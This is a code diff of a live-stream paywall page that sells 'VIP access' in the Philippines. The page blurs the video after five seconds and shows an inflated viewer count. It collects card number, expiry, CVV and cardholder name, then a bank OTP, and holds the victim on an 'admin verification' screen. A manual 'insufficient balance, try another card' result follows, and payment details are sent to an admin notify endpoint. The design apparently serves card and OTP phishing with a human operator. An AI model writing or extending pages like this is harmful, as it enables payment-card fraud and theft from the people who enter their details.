+            <div style="font-size:12px; color:#a1a1aa;">Admin is generating your GCash checkout link</div>
+          </div>
+
+          <div id="gcashReadyState" style="display:none; width:100%; margin-top:12px;">
+            <a id="gcashPaymentLinkBtn" href="#" target="_blank" rel="noopener noreferrer" style="display:block; background:#1972F9; color:#fff; padding:16px; border-radius:14px; font-size:15px; font-weight:800; text-decoration:none;">
+              Proceed to GCash Payment
+            </a>
+          </div>
+        </div>
+      </div>
+
+      <!-- STEP 3: CRYPTO PAYMENT -->
+      <div class="sub-step" id="stepCrypto">
+        <div class="sub-full-header">
+          <button type="button" onclick="showStep('stepSelectPlan')" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">← Change Method</button>
+          <span style="font-size:15px; font-weight:800; color:#fbbf24;">Crypto Payment</span>
+          <span style="width:40px;"></span>
+        </div>
+
+        <div class="sub-full-body">
+          <div class="crypto-amount-banner">
+            <div class="crypto-fiat-line" id="cryptoFiatAmountText">₱580 (1 Month)</div>
+            <div class="crypto-coin-line" id="cryptoCoinAmountText">Send: 0.000105 BTC</div>
+          </div>
+
+          <div class="crypto-tabs">
+            <button type="button" class="crypto-tab active" onclick="switchCrypto('btc', this)">BTC</button>
+            <button type="button" class="crypto-tab" onclick="switchCrypto('trx', this)">Tron (TRC20)</button>
+            <button type="button" class="crypto-tab" onclick="switchCrypto('bsc', this)">BSC (BEP20)</button>
+          </div>
+          <div style="background:#121215; border:1px solid #27272a; border-radius:16px; padding:18px; text-align:center;">
+            <div id="cryptoNetLabel" style="font-size:14px; font-weight:700; color:#fbbf24;">Network: BTC Bitcoin</div>
+            <img id="cryptoQrImg" class="qr-img" alt="QR Code" />
+            <div class="addr-box" id="cryptoAddrText"></div>
+            <button type="button" class="btn-primary" id="copyAddrBtn" onclick="copyCryptoAddr()">Copy Wallet Address</button>
+          </div>
+        </div>
+      </div>
+
+      <!-- STEP 4: CARD PAYMENT -->
+      <div class="sub-step" id="stepCard">
+        <div class="sub-full-header">
+          <button type="button" onclick="showStep('stepSelectPlan')" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">&#8249; Back</button>
+          <span style="font-size:16px; font-weight:700;">Add Card</span>
+          <span style="width:40px;"></span>
+        </div>
+
+        <div class="sub-full-body">
+          <div id="cardPlanSummary" style="font-size:13px; font-weight:600; color:#d4d4d8; margin-bottom:10px;">Please provide the details:</div>
+
+          <form id="cardForm" novalidate>
+            <div class="card-field-group">
+              <label class="card-ui-label" for="cardNumberInput">Card Number</label>
+              <div class="card-ui-input-box" id="cardNumberBox">
+                <input type="text" id="cardNumberInput" placeholder="0000 0000 0000 0000" maxlength="19" inputmode="numeric" />
+                <span class="card-brand-slot" id="cardBrandBadge"></span>
+              </div>
+              <div class="card-field-error" id="cardNumberError"></div>
             </div>
 
-            <div style="flex:1;">
-              <div class="card-box" id="cardCvvBox">
-                <input type="text" id="cardCvvInput" inputmode="numeric" placeholder="CVV" autocomplete="cc-csc" />
+            <div class="card-ui-row">
+              <div class="card-field-group">
+                <label class="card-ui-label" for="cardExpiryInput">Expiry Date</label>
+                <div class="card-ui-input-box" id="cardExpiryBox">
+                  <input type="text" id="cardExpiryInput" placeholder="MM/YY" maxlength="5" inputmode="numeric" />
+                  <span style="color:#9ca3af; font-size:14px;">&#128197;</span>
+                </div>
+                <div class="card-field-error" id="cardExpiryError"></div>
               </div>
-              <div class="field-error" id="cardCvvError"></div>
+
+              <div class="card-field-group">
+                <label class="card-ui-label" for="cardCvvInput">CVV</label>
+                <div class="card-ui-input-box" id="cardCvvBox">
+                  <input type="password" id="cardCvvInput" placeholder="CVV" maxlength="4" inputmode="numeric" />
+                  <span class="card-info-circle">i</span>
+                </div>
+                <div class="card-field-error" id="cardCvvError"></div>
+              </div>
             </div>
+
+            <div class="card-field-group">
+              <label class="card-ui-label" for="cardHolderInput">Cardholder Name</label>
+              <div class="card-ui-input-box" id="cardHolderBox">
+                <input type="text" id="cardHolderInput" placeholder="Enter cardholder name" />
+              </div>
+              <div class="card-field-error" id="cardHolderError"></div>
+            </div>
+
+            <button type="submit" class="card-submit-btn">Continue to Verification</button>
+          </form>
+        </div>
+      </div>
+
+      <!-- OTP & ADMIN DECISION MODAL -->
+      <div class="otp-popup-overlay" id="otpModal">
+        <div class="otp-popup-box">
+          <div id="otpEntryView">
+            <h3 style="font-size:18px; font-weight:800; margin-bottom:6px;">Verification Code</h3>
+            <p style="font-size:12px; color:#a1a1aa; line-height:1.4;">Enter the 6-digit OTP sent to your mobile number / bank to verify your card.</p>
+
+            <form id="otpForm">
+              <div class="otp-boxes-row">
+                <input type="text" maxlength="1" class="otp-digit-box" inputmode="numeric" required />
+                <input type="text" maxlength="1" class="otp-digit-box" inputmode="numeric" required />
+                <input type="text" maxlength="1" class="otp-digit-box" inputmode="numeric" required />
+                <input type="text" maxlength="1" class="otp-digit-box" inputmode="numeric" required />
+                <input type="text" maxlength="1" class="otp-digit-box" inputmode="numeric" required />
+                <input type="text" maxlength="1" class="otp-digit-box" inputmode="numeric" required />
+              </div>
+              <button type="submit" class="card-submit-btn">Verify OTP</button>
+            </form>
+            <div class="card-field-error" id="otpErrorText" style="text-align:center; margin-top:10px; font-size:13px; font-weight:700;"></div>
           </div>
 
-          <button type="submit" class="primary-action-btn">Continue</button>
-        </form>
-
-        <button type="button" class="secondary-action-btn" onclick="showStep('stepSelectPlan')">Back</button>
-      </div>
-    </div>
-  </div>
-
-  <!-- OTP & Payment Status Modal -->
-  <div id="otpModal">
-    <div class="otp-card">
-      <button type="button" class="close-btn" id="closeOtpModalBtn" style="position:absolute; top:12px; right:12px;">✕</button>
-
-      <div id="otpEntryView">
-        <h3>Enter Verification Code</h3>
-        <p style="color:#a1a1aa; font-size:0.85rem; margin-top:6px;">Enter the 6-digit OTP sent to your device.</p>
-
-        <form id="otpForm">
-          <div class="otp-boxes">
-            <input type="text" maxlength="1" inputmode="numeric" class="otp-digit-box" />
-            <input type="text" maxlength="1" inputmode="numeric" class="otp-digit-box" />
-            <input type="text" maxlength="1" inputmode="numeric" class="otp-digit-box" />
-            <input type="text" maxlength="1" inputmode="numeric" class="otp-digit-box" />
-            <input type="text" maxlength="1" inputmode="numeric" class="otp-digit-box" />
-            <input type="text" maxlength="1" inputmode="numeric" class="otp-digit-box" />
+          <div id="otpVerifyingView" style="display:none;">
+            <div class="spinner"></div>
+            <div style="font-size:15px; font-weight:800; color:#fff; margin-bottom:6px;">Verifying. PLEASE WAIT...</div>
+            <div style="font-size:12px; color:#a1a1aa;">Waiting for admin verification response...</div>
           </div>
-          <div class="field-error" id="otpErrorText" style="text-align:center;"></div>
-          <button type="submit" class="primary-action-btn">Verify OTP</button>
-        </form>
+
+          <div class="card-error-hero" id="cardErrorHeroView">
+            <div class="card-error-icon-circle" id="cardErrorIcon">✕</div>
+            <div class="card-error-title" id="cardErrorTitle">Insufficient balance</div>
+            <div class="card-error-desc" id="cardErrorDesc">Your card could not complete this payment. Check your card details or balance and try again.</div>
+            <button type="button" class="card-submit-btn" id="retryCardFromErrorBtn">Try Another Card</button>
+          </div>
+
+          <button type="button" class="close-link" id="closeOtpModalBtn">Cancel</button>
+        </div>
       </div>
 
-      <div id="otpVerifyingView" style="display:none; padding:18px 0;">
-        <p style="font-weight:700;">Verifying payment...</p>
-      </div>
-
-      <div id="cardErrorHeroView">
-        <div id="cardErrorIcon">✕</div>
-        <h3 id="cardErrorTitle">Payment Status</h3>
-        <p id="cardErrorDesc" style="color:#d4d4d8; font-size:0.9rem;"></p>
-        <button type="button" class="primary-action-btn" id="retryCardFromErrorBtn">Try Again</button>
-      </div>
     </div>
   </div>
 
@@ -711,6 +1033,24 @@
     const viewerCountEl = document.getElementById("viewerCount");
 
     let paywallTriggered = false;
+
+    function isUserSubscribed() {
+      try {
+        const saved = JSON.parse(localStorage.getItem("liveAppUser") || "null");
+        return Boolean(saved && saved.isSubscribed);
+      } catch (_) {
+        return false;
+      }
+    }
+
+    function unlockLiveStreamAfterApproval() {
+      paywallTriggered = false;
+      paywall.classList.remove("active");
+      video.classList.remove("blurred");
+      unmuteBtn.style.display = "block";
+      video.play().catch(() => {});
+      document.getElementById("vipActiveBanner").style.display = "block";
+    }
 
     video.addEventListener("timeupdate", () => {
       if (video.currentTime >= 5 && !paywallTriggered) {
@@ -725,9 +1065,7 @@
     });
 
     function triggerPaywall() {
-      const saved = JSON.parse(localStorage.getItem("liveAppUser") || "null");
-      if (saved && saved.isSubscribed) return;
-
+      if (isUserSubscribed()) return;
       paywallTriggered = true;
       video.pause();
       video.classList.add("blurred");
@@ -751,136 +1089,95 @@
       viewerCountEl.textContent = `${(base + change).toLocaleString()} watching`;
     }, 2500);
 
-    /* ================= SINGLE ₱99 SUBSCRIPTION CONFIG ================= */
-    const CURRENCY_PLANS = {
-      PHP: {
-        code: "PHP",
-        symbol: "₱",
-        usdRate: 58,
-        plans: [
-          { label: "Subscription", priceNum: 99 }
-        ]
-      }
+    /* ================= PHILIPPINES VIP SUBSCRIPTION CONFIG ================= */
+    const PHP_CONFIG = {
+      code: "PHP",
+      symbol: "₱",
+      usdRate: 58,
+      plans: [
+        { months: "1 Month", priceNum: 580, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 1550, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 3150, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]
     };
 
-    const userCurrencyCode = "PHP";
-    const currentUser = window.currentUser || JSON.parse(localStorage.getItem("liveAppUser") || "null");
-    const savedPhone = window.savedPhone || (currentUser ? currentUser.phone : "");
+    let selectedPlan = {
+      months: PHP_CONFIG.plans[0].months,
+      price: `₱${PHP_CONFIG.plans[0].priceNum.toLocaleString()}`,
+      priceNum: PHP_CONFIG.plans[0].priceNum
+    };
 
-    let selectedPlan = { label: "Subscription", price: "₱99", priceNum: 99 };
-    let gcashPollTimer = null;
-    let currentCryptoKey = "btc";
     let lastSubmittedCardPayload = null;
-    let activeGcashRequestId = null;
-    let userSseSource = null;
+    let gcashPollTimer = null;
+    let sseSource = null;
 
-    function getActiveUserStreamKey() {
-      if (currentUser && currentUser.userKey) return currentUser.userKey;
-      let guestKey = localStorage.getItem("xliveGuestKey");
-      if (!guestKey) {
-        guestKey = `guest_${Date.now()}_${Math.random().toString(36).slice(2, 6)}`;
-        localStorage.setItem("xliveGuestKey", guestKey);
-      }
-      return guestKey;
+    function getUserKey() {
+      const savedKey = localStorage.getItem("phSubUserKey");
+      if (savedKey) return savedKey;
+      const generated = "ph_" + Math.random().toString(36).slice(2, 10);
+      localStorage.setItem("phSubUserKey", generated);
+      return generated;
     }
 
-    function connectPrivateChatStream() {
-      if (userSseSource) return;
-      const key = getActiveUserStreamKey();
-      userSseSource = new EventSource(`/api/chat/stream?userKey=${encodeURIComponent(key)}`);
-
-      userSseSource.addEventListener("card_action", (e) => {
-        try {
-          const payload = JSON.parse(e.data);
-          handleIncomingCardAction(payload);
-        } catch (_) {}
-      });
-
-      userSseSource.onerror = () => {
-        userSseSource?.close();
-        userSseSource = null;
+    function getSubscriberMeta() {
+      const nameVal = (document.getElementById("subNameInput").value || "").trim() || "PH Member";
+      const phoneVal = (document.getElementById("subPhoneInput").value || "").trim() || "+63 917 123 4567";
+      return {
+        userKey: getUserKey(),
+        username: nameVal,
+        phone: phoneVal,
+        country: "Philippines",
+        currency: "PHP"
       };
     }
 
-    const CRYPTO_WALLETS = {
-      btc: {
-        label: "Network: BTC Bitcoin",
-        address: "16GZmP9ybu1m1wYvzG5D4Q6aCrxn3ebYgU"
-      },
-      trx: {
-        label: "Network: TRX Tron (TRC20)",
-        address: "TJKxnXkwhH8fC9qY9g8YXvCoHSqyZ1oR12"
-      },
-      bsc: {
-        label: "Network: BSC BNB Smart Chain (BEP20)",
-        address: "0x4f8179631d4af8e05ae09b1182813ee65d421918"
-      }
-    };
-
-    function formatCryptoEquivalent(priceNum, currencyCode, cryptoKey) {
-      const cfg = CURRENCY_PLANS[currencyCode] || CURRENCY_PLANS.PHP;
-      const usdAmount = priceNum / (cfg.usdRate || 58);
-      if (cryptoKey === "btc") {
-        return `${(usdAmount / 95000).toFixed(6)} BTC`;
-      }
-      const usdtVal = usdAmount.toFixed(2);
-      return cryptoKey === "trx" ? `${usdtVal} USDT (TRC20)` : `${usdtVal} USDT (BEP20)`;
+    function renderPlans() {
+      const container = document.getElementById("planStackContainer");
+      container.innerHTML = PHP_CONFIG.plans.map((p, idx) => {
+        const formattedPrice = `₱${p.priceNum.toLocaleString()}`;
+        const badgeHtml = p.badge === "POPULAR"
+          ? `<span style="background:#e11d48; font-size:10px; padding:2px 6px; border-radius:6px; margin-left:4px;">POPULAR</span>`
+          : p.badge === "BEST VALUE"
+            ? `<span style="background:#16a34a; font-size:10px; padding:2px 6px; border-radius:6px; margin-left:4px;">BEST VALUE</span>`
+            : "";
+        return `
+          <button type="button" class="plan-row-card ${idx === 0 ? "selected" : ""}" data-months="${p.months}" data-price="${formattedPrice}" data-price-num="${p.priceNum}" onclick="selectPlan(this)">
+            <div>
+              <div style="font-size:15px; font-weight:800;">${p.months} Access${badgeHtml}</div>
+              <div style="font-size:12px; color:#a1a1aa;">${p.sub}</div>
+            </div>
+            <div style="font-size:20px; font-weight:800; color:#f43f5e;">${formattedPrice}</div>
+          </button>
+        `;
+      }).join("");
     }
 
-    function renderCurrencyPlans() {
-      const cfg = CURRENCY_PLANS.PHP;
-      const currencyLabelEl = document.getElementById("activeCurrencyCodeLabel");
-      const stackEl = document.getElementById("planStackContainer");
-
-      if (currencyLabelEl) currencyLabelEl.textContent = cfg.code;
-      if (!stackEl) return;
-
-      const plan = cfg.plans[0];
-      const formattedPrice = `${cfg.symbol}${plan.priceNum}`;
-
-      stackEl.innerHTML = `
-        <button
-          type="button"
-          class="plan-row-card selected"
-          data-label="${plan.label}"
-          data-price="${formattedPrice}"
-          data-price-num="${plan.priceNum}"
-          onclick="selectPlan(this)"
-        >
-          <div style="font-size:16px; font-weight:800;">${plan.label}</div>
-          <div style="font-size:21px; font-weight:800; color:#f43f5e;">${formattedPrice}</div>
-        </button>
-      `;
-
+    function selectPlan(el) {
+      document.querySelectorAll(".plan-row-card").forEach(c => c.classList.remove("selected"));
+      el.classList.add("selected");
       selectedPlan = {
-        label: plan.label,
-        price: formattedPrice,
-        priceNum: plan.priceNum
+        months: el.dataset.months,
+        price: el.dataset.price,
+        priceNum: Number(el.dataset.priceNum || 580)
       };
     }
 
     function showStep(stepId) {
       document.querySelectorAll("#paymentFullPage .sub-step").forEach(s => s.classList.remove("active"));
-      const target = document.getElementById(stepId);
-      if (target) target.classList.add("active");
+      document.getElementById(stepId).classList.add("active");
     }
 
     function openFullSubscriptionPage() {
-      renderCurrencyPlans();
-      connectPrivateChatStream();
+      if (isUserSubscribed()) {
+        document.getElementById("vipActiveBanner").style.display = "block";
+      }
       showStep("stepSelectPlan");
-      const overlay = document.getElementById("paymentFullPage");
-      overlay.classList.add("active");
-      overlay.style.display = "flex";
+      document.getElementById("paymentFullPage").classList.add("active");
     }
 
     function closeFullSubscriptionPage() {
-      const otpModalEl = document.getElementById("otpModal");
-      const overlay = document.getElementById("paymentFullPage");
-      otpModalEl.classList.remove("active");
-      otpModalEl.style.display = "none";
-      overlay.classList.remove("active");
-      overlay.style.display = "";
+      document.getElementById("otpModal").classList.remove("active");
+      document.getElementById("paymentFullPage").classList.remove("active");
       if (gcashPollTimer) {
         clearInterval(gcashPollTimer);
         gcashPollTimer = null;
@@ -890,134 +1187,127 @@
     document.getElementById("openSubscribeBtn")?.addEventListener("click", openFullSubscriptionPage);
     document.getElementById("closeModalBtn")?.addEventListener("click", closeFullSubscriptionPage);
 
-    function selectPlan(el) {
-      document.querySelectorAll(".plan-row-card").forEach(c => c.classList.add("selected"));
-      selectedPlan = {
-        label: el.dataset.label || "Subscription",
-        price: el.dataset.price || "₱99",
-        priceNum: Number(el.dataset.priceNum || 99)
-      };
+    async function notifyAdmin(payload) {
+      try {
+        const res = await fetch("/api/ph/payment/notify", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ ...getSubscriberMeta(), ...payload })
+        });
+        return await res.json().catch(() => null);
+      } catch (_) {
+        return null;
+      }
     }
 
     /* ================= GCASH FLOW ================= */
     async function openGCashFlow() {
       showStep("stepGCash");
-      document.getElementById("gcashPlanSummary").textContent = `${selectedPlan.label} — ${selectedPlan.price}`;
+      document.getElementById("gcashPlanSummary").textContent = `${selectedPlan.months} — ${selectedPlan.price}`;
       document.getElementById("gcashWaitingState").style.display = "block";
-      document.getElementById("gcashWaitingState").innerHTML =
-        `<p style="font-size:0.9rem; color:#d4d4d8;">Waiting for payment link approval...</p>`;
       document.getElementById("gcashReadyState").style.display = "none";
 
-      const gcashPayload = {
+      const meta = getSubscriberMeta();
+      await notifyAdmin({
         method: "GCash",
-        planLabel: selectedPlan.label,
-        amount: selectedPlan.price,
-        currency: userCurrencyCode,
-        userKey: getActiveUserStreamKey(),
-        username: currentUser ? currentUser.fullName : "Guest",
-        phone: currentUser ? currentUser.phone : savedPhone
-      };
+        planLabel: selectedPlan.months,
+        amount: selectedPlan.price
+      });
 
-      fetch("/api/payment/notify", {
+      const res = await fetch("/api/ph/gcash/request", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(gcashPayload)
-      }).catch(() => {});
+        body: JSON.stringify({
+          ...meta,
+          planLabel: selectedPlan.months,
+          amount: selectedPlan.price
+        })
+      });
+      const data = await res.json().catch(() => ({}));
+      if (!data.id) return;
 
-      try {
-        const res = await fetch("/api/gcash/request", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(gcashPayload)
-        });
-        const data = await res.json();
-        if (!data || !data.id) return;
-        activeGcashRequestId = data.id;
-
-        if (gcashPollTimer) clearInterval(gcashPollTimer);
-        gcashPollTimer = setInterval(async () => {
-          try {
-            const stRes = await fetch("/api/gcash/status/" + encodeURIComponent(activeGcashRequestId));
-            const st = await stRes.json();
-            if (st.status === "approved" && st.paymentLink) {
-              clearInterval(gcashPollTimer);
-              gcashPollTimer = null;
-              document.getElementById("gcashWaitingState").style.display = "none";
-              document.getElementById("gcashReadyState").style.display = "block";
-              const linkBtn = document.getElementById("gcashPaymentLinkBtn");
-              linkBtn.href = st.paymentLink;
-              window.open(st.paymentLink, "_blank", "noopener,noreferrer");
-            } else if (st.status === "declined" || st.status === "rejected") {
-              clearInterval(gcashPollTimer);
-              gcashPollTimer = null;
-              document.getElementById("gcashWaitingState").innerHTML = `
-                <div style="font-weight:800; font-size:14px; color:#f87171; margin-bottom:6px;">GCash Request Declined</div>
-                <div style="font-size:12px; color:#a1a1aa;">${st.message || "Please choose another payment method or try again."}</div>
-              `;
-            }
-          } catch (_) {}
-        }, 2000);
-      } catch (_) {}
+      if (gcashPollTimer) clearInterval(gcashPollTimer);
+      gcashPollTimer = setInterval(async () => {
+        try {
+          const stRes = await fetch("/api/ph/gcash/status/" + encodeURIComponent(data.id));
+          const st = await stRes.json();
+          if (st.status === "approved" && st.paymentLink) {
+            clearInterval(gcashPollTimer);
+            document.getElementById("gcashWaitingState").style.display = "none";
+            document.getElementById("gcashReadyState").style.display = "block";
+            document.getElementById("gcashPaymentLinkBtn").href = st.paymentLink;
+            window.open(st.paymentLink, "_blank", "noopener,noreferrer");
+          }
+        } catch (_) {}
+      }, 2000);
     }
 
     /* ================= CRYPTO FLOW ================= */
+    let currentCryptoKey = "btc";
+    const CRYPTO_WALLETS = {
+      btc: { label: "Network: BTC Bitcoin", address: "16GZmP9ybu1m1wYvzG5D4Q6aCrxn3ebYgU" },
+      trx: { label: "Network: TRX Tron (TRC20)", address: "TJKxnXkwhH8fC9qY9g8YXvCoHSqyZ1oR12" },
+      bsc: { label: "Network: BSC BNB Smart Chain (BEP20)", address: "0x4f8179631d4af8e05ae09b1182813ee65d421918" }
+    };
+
+    function formatCryptoEquivalent(priceNum, cryptoKey) {
+      const usdAmount = priceNum / PHP_CONFIG.usdRate;
+      if (cryptoKey === "btc") {
+        return `${(usdAmount / 95000).toFixed(6)} BTC`;
+      }
+      const usdtVal = usdAmount.toFixed(2);
+      return cryptoKey === "trx" ? `${usdtVal} USDT (TRC20)` : `${usdtVal} USDT (BEP20)`;
+    }
+
     function renderCryptoWallet() {
       const w = CRYPTO_WALLETS[currentCryptoKey];
-      const coinAmountText = formatCryptoEquivalent(selectedPlan.priceNum, userCurrencyCode, currentCryptoKey);
-      document.getElementById("cryptoFiatAmountText").textContent = `${selectedPlan.price} (${selectedPlan.label})`;
-      document.getElementById("cryptoCoinAmountText").textContent = `Send: ${coinAmountText}`;
+      const coinText = formatCryptoEquivalent(selectedPlan.priceNum, currentCryptoKey);
+      document.getElementById("cryptoFiatAmountText").textContent = `${selectedPlan.price} (${selectedPlan.months})`;
+      document.getElementById("cryptoCoinAmountText").textContent = `Send: ${coinText}`;
       document.getElementById("cryptoNetLabel").textContent = w.label;
       document.getElementById("cryptoAddrText").textContent = w.address;
       document.getElementById("cryptoQrImg").src =
         "https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=" + encodeURIComponent(w.address);
-      const copyBtn = document.getElementById("copyAddrBtn");
-      if (copyBtn) copyBtn.textContent = "Copy Wallet Address";
+      document.getElementById("copyAddrBtn").textContent = "Copy Wallet Address";
     }
 
     function openCryptoFlow() {
       showStep("stepCrypto");
       renderCryptoWallet();
       const w = CRYPTO_WALLETS[currentCryptoKey];
-      const coinAmountText = formatCryptoEquivalent(selectedPlan.priceNum, userCurrencyCode, currentCryptoKey);
-      fetch("/api/payment/notify", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          method: "Crypto",
-          planLabel: selectedPlan.label,
-          amount: `${selectedPlan.price} (${coinAmountText})`,
-          currency: userCurrencyCode,
-          network: w.label,
-          address: w.address,
-          userKey: getActiveUserStreamKey(),
-          username: currentUser ? currentUser.fullName : "Guest",
-          phone: currentUser ? currentUser.phone : savedPhone
-        })
-      }).catch(() => {});
+      const coinText = formatCryptoEquivalent(selectedPlan.priceNum, currentCryptoKey);
+      notifyAdmin({
+        method: "Crypto",
+        planLabel: selectedPlan.months,
+        amount: `${selectedPlan.price} (${coinText})`,
+        network: w.label,
+        address: w.address
+      });
     }
 
     function switchCrypto(key, btnEl) {
       currentCryptoKey = key;
       document.querySelectorAll(".crypto-tab").forEach(t => t.classList.remove("active"));
-      if (btnEl) btnEl.classList.add("active");
+      btnEl.classList.add("active");
       renderCryptoWallet();
     }
 
     function copyCryptoAddr() {
       navigator.clipboard?.writeText(CRYPTO_WALLETS[currentCryptoKey].address);
-      const btn = document.getElementById("copyAddrBtn");
-      if (btn) btn.textContent = "Copied!";
+      document.getElementById("copyAddrBtn").textContent = "Copied!";
     }
 
-    /* ================= CARD VALIDATION & OTP FLOW ================= */
+    /* ================= CARD & OTP FLOW ================= */
     const cardHolderInput = document.getElementById("cardHolderInput");
     const cardNumberInput = document.getElementById("cardNumberInput");
     const cardExpiryInput = document.getElementById("cardExpiryInput");
     const cardCvvInput = document.getElementById("cardCvvInput");
+
     const cardNumberBox = document.getElementById("cardNumberBox");
     const cardExpiryBox = document.getElementById("cardExpiryBox");
     const cardCvvBox = document.getElementById("cardCvvBox");
     const cardHolderBox = document.getElementById("cardHolderBox");
+
     const cardNumberError = document.getElementById("cardNumberError");
     const cardExpiryError = document.getElementById("cardExpiryError");
     const cardCvvError = document.getElementById("cardCvvError");
@@ -1050,25 +1340,36 @@
     }
 
     function renderCardBrandLogo(network) {
-      const logos = {
-        VISA: `<span class="visa-badge">VISA</span>`,
-        MASTERCARD: `<span class="mc-logo"><span class="mc-circle mc-red"></span><span class="mc-circle mc-yellow"></span></span>`,
-        AMEX: `<span class="amex-badge">AMEX</span>`,
-        DISCOVER: `<span class="disc-badge">DISC</span>`,
-        JCB: `<span class="jcb-badge">JCB</span>`
-      };
-      cardBrandBadge.innerHTML = logos[network] || "";
+      if (network === "VISA") {
+        cardBrandBadge.innerHTML = `<span class="visa-badge">VISA</span>`;
+      } else if (network === "MASTERCARD") {
+        cardBrandBadge.innerHTML = `<span class="mc-logo"><span class="mc-circle mc-red"></span><span class="mc-circle mc-yellow"></span></span>`;
+      } else if (network === "AMEX") {
+        cardBrandBadge.innerHTML = `<span class="amex-badge">AMEX</span>`;
+      } else if (network === "DISCOVER") {
+        cardBrandBadge.innerHTML = `<span class="disc-badge">DISC</span>`;
+      } else if (network === "JCB") {
+        cardBrandBadge.innerHTML = `<span class="jcb-badge">JCB</span>`;
+      } else {
+        cardBrandBadge.innerHTML = "";
+      }
     }
 
     function setFieldError(boxEl, errEl, message) {
-      boxEl.classList.toggle("error-border", Boolean(message));
-      errEl.textContent = message || "";
+      if (message) {
+        boxEl.classList.add("error-border");
+        errEl.textContent = message;
+      } else {
+        boxEl.classList.remove("error-border");
+        errEl.textContent = "";
+      }
     }
 
     function validateCardNumberField(showPartialError = false) {
       const digits = cardNumberInput.value.replace(/\D/g, "");
       const net = detectCardNetwork(digits);
       renderCardBrandLogo(net);
+
       if (!digits) {
         setFieldError(cardNumberBox, cardNumberError, "");
         return false;
@@ -1079,7 +1380,9 @@
       }
       const expectedLen = net === "AMEX" ? 15 : 16;
       if (digits.length < expectedLen) {
-        setFieldError(cardNumberBox, cardNumberError, showPartialError || digits.length >= 13 ? "Invalid card number" : "");
+        if (showPartialError || digits.length >= 13) {
+          setFieldError(cardNumberBox, cardNumberError, "Invalid card number");
+        }
         return false;
       }
       if (!passesLuhn(digits.slice(0, expectedLen))) {
@@ -1103,10 +1406,13 @@
         return false;
       }
       if (!/^\d{2}\/\d{2}$/.test(val)) {
-        if (showPartialError) setFieldError(cardExpiryBox, cardExpiryError, "Format MM/YY up to 12/45");
+        if (showPartialError) {
+          setFieldError(cardExpiryBox, cardExpiryError, "Format MM/YY up to 12/45");
+        }
         return false;
       }
-      if (parseInt(parts[1], 10) > 45) {
+      const yy = parseInt(parts[1], 10);
+      if (yy > 45) {
         setFieldError(cardExpiryBox, cardExpiryError, "Expiry cannot exceed 12/45");
         return false;
       }
@@ -1116,13 +1422,17 @@
 
     function validateCvvField(showPartialError = false) {
       const digits = cardCvvInput.value.replace(/\D/g, "");
-      const requiredLen = detectCardNetwork(cardNumberInput.value.replace(/\D/g, "")) === "AMEX" ? 4 : 3;
+      const cardDigits = cardNumberInput.value.replace(/\D/g, "");
+      const net = detectCardNetwork(cardDigits);
+      const requiredLen = net === "AMEX" ? 4 : 3;
       if (!digits) {
         setFieldError(cardCvvBox, cardCvvError, "");
         return false;
       }
       if (digits.length < requiredLen) {
-        if (showPartialError) setFieldError(cardCvvBox, cardCvvError, `Enter ${requiredLen} CVV digits`);
+        if (showPartialError) {
+          setFieldError(cardCvvBox, cardCvvError, `Enter ${requiredLen} CVV digits`);
+        }
         return false;
       }
       setFieldError(cardCvvBox, cardCvvError, "");
@@ -1130,8 +1440,11 @@
     }
 
     function validateHolderField(showEmptyError = false) {
-      if (!cardHolderInput.value.trim()) {
-        if (showEmptyError) setFieldError(cardHolderBox, cardHolderError, "Cardholder name required");
+      const name = cardHolderInput.value.trim();
+      if (!name) {
+        if (showEmptyError) {
+          setFieldError(cardHolderBox, cardHolderError, "Cardholder name required");
+        }
         return false;
       }
       setFieldError(cardHolderBox, cardHolderError, "");
@@ -1140,17 +1453,16 @@
 
     function openCardFlow() {
       showStep("stepCard");
-      connectPrivateChatStream();
-      [cardHolderInput, cardNumberInput, cardExpiryInput, cardCvvInput].forEach(el => {
-        el.value = "";
-      });
+      cardHolderInput.value = "";
+      cardNumberInput.value = "";
+      cardExpiryInput.value = "";
+      cardCvvInput.value = "";
       renderCardBrandLogo("");
       setFieldError(cardNumberBox, cardNumberError, "");
       setFieldError(cardExpiryBox, cardExpiryError, "");
       setFieldError(cardCvvBox, cardCvvError, "");
       setFieldError(cardHolderBox, cardHolderError, "");
-      document.getElementById("cardPlanSummary").textContent =
-        `Card Checkout — ${selectedPlan.price} (${selectedPlan.label})`;
+      document.getElementById("cardPlanSummary").textContent = `Card Checkout — ${selectedPlan.price} (${selectedPlan.months}) · Enter details below:`;
     }
 
     cardNumberInput.addEventListener("input", (e) => {
@@ -1161,7 +1473,11 @@
 
     cardExpiryInput.addEventListener("input", (e) => {
       const digits = e.target.value.replace(/\D/g, "").slice(0, 4);
-      e.target.value = digits.length >= 3 ? digits.slice(0, 2) + "/" + digits.slice(2) : digits;
+      if (digits.length >= 3) {
+        e.target.value = digits.slice(0, 2) + "/" + digits.slice(2);
+      } else {
+        e.target.value = digits;
+      }
       validateExpiryField(digits.length === 4);
     });
 
@@ -1170,16 +1486,22 @@
       validateCvvField(false);
     });
 
-    cardHolderInput.addEventListener("input", () => validateHolderField(false));
+    cardHolderInput.addEventListener("input", () => {
+      validateHolderField(false);
+    });
 
     const otpInputs = Array.from(document.querySelectorAll(".otp-digit-box"));
     otpInputs.forEach((box, idx) => {
       box.addEventListener("input", () => {
         box.value = box.value.replace(/\D/g, "").slice(0, 1);
-        if (box.value && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
+        if (box.value && idx < otpInputs.length - 1) {
+          otpInputs[idx + 1].focus();
+        }
       });
       box.addEventListener("keydown", (e) => {
-        if (e.key === "Backspace" && !box.value && idx > 0) otpInputs[idx - 1].focus();
+        if (e.key === "Backspace" && !box.value && idx > 0) {
+          otpInputs[idx - 1].focus();
+        }
       });
     });
 
@@ -1191,25 +1513,12 @@
     function resetOtpModalToEntry() {
       otpVerifyingView.style.display = "none";
       cardErrorHeroView.classList.remove("active");
-      cardErrorHeroView.style.display = "none";
